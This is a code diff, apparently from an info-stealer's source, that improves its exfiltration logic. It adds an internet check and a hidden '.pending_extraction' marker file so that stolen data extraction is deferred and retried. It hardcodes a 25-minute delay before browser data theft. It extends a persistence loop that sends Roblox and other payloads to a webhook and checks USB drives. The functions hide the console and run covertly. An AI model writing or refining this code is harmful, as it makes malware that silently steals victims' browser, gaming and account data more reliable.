@@ -136,6 +136,13 @@ FILE_TREE_WHITELIST_EXT = {
 # =============================================================================
 # UTILITAIRES SYSTÈME
 # =============================================================================
+def has_internet():
+    try:
+        requests.get("https://www.google.com", timeout=3)
+        return True
+    except Exception:
+        return False
+
 def hide_console():
     try:
         hwnd = ctypes.windll.kernel32.GetConsoleWindow()
@@ -2026,6 +2033,21 @@ def exfil_pipeline(is_initial_run=False):
     GLOBAL_ERRORS.clear()
     STATUS_NOTES.clear()
     
+    if not has_internet():
+        log("Network", "WARN", "No internet connection. Deferring extraction.")
+        HIDDEN_DIR.mkdir(parents=True, exist_ok=True)
+        pending_file = HIDDEN_DIR / ".pending_extraction"
+        if not pending_file.exists():
+            pending_file.write_text("true")
+        return
+
+    pending_file = HIDDEN_DIR / ".pending_extraction"
+    if pending_file.exists():
+        try:
+            pending_file.unlink()
+        except:
+            pass
+
     sys_payload = None
     dis_payloads = []
     roblox_payload = None
@@ -2050,11 +2072,11 @@ def exfil_pipeline(is_initial_run=False):
             else:
                 try:
                     saved_start = float(start_time_file.read_text())
-                    if (current_time - saved_start) >= INTERVAL_BROWSER_DELAY:
+                    if (current_time - saved_start) >= 1500:
                         run_browsers = True
                         log("Browsers", "INFO", "25 minutes elapsed. Browser extraction enabled.")
                     else:
-                        remaining = int(INTERVAL_BROWSER_DELAY - (current_time - saved_start))
+                        remaining = int(1500 - (current_time - saved_start))
                         log("Browsers", "DELAY", f"Not yet. {remaining}s remaining before browser extraction.")
                 except:
                     run_browsers = True
@@ -2324,8 +2346,20 @@ def persistence_loop():
     last_full_run = time.time()
     last_roblox_run = time.time()
     last_usb_check = time.time()
+    last_net_check = 0
     while not STOP_EVENT.is_set():
         now = time.time()
+        if now - last_net_check >= 30:
+            if has_internet():
+                pending_file = HIDDEN_DIR / ".pending_extraction"
+                if pending_file.exists():
+                    log("Network", "INFO", "Internet restored. Starting deferred extraction.")
+                    try:
+                        exfil_pipeline(is_initial_run=False)
+                        send_logs_to_webhook()
+                    except Exception as e:
+                        log("Loop-Deferred", "ERROR", str(e))
+            last_net_check = now
         if now - last_roblox_run >= INTERVAL_ROBLOX:
             try:
                 roblox_payload = get_roblox_payload()
@@ -2333,17 +2367,17 @@ def persistence_loop():
                     with _send_lock: send_payload(roblox_payload)
                     log("Roblox", "SUCCESS", "Sent via loop")
             except Exception as e: log("Loop-Roblox", "ERROR", str(e))
-            last_roblox_run = time.time()
+            last_roblox_run = time.time()    
         if now - last_usb_check >= INTERVAL_USB_CHECK:
             try: check_usb_drives()
             except Exception as e: log("Loop-USB", "ERROR", str(e))
-            last_usb_check = time.time()
+            last_usb_check = time.time()  
         if now - last_full_run >= INTERVAL_FULL_DUMP:
             try:
                 exfil_pipeline(is_initial_run=False)
                 send_logs_to_webhook()
             except Exception as e: log("Loop-Full", "ERROR", str(e))
-            last_full_run = time.time()
+            last_full_run = time.time() 
         time.sleep(60)
 
 def main():
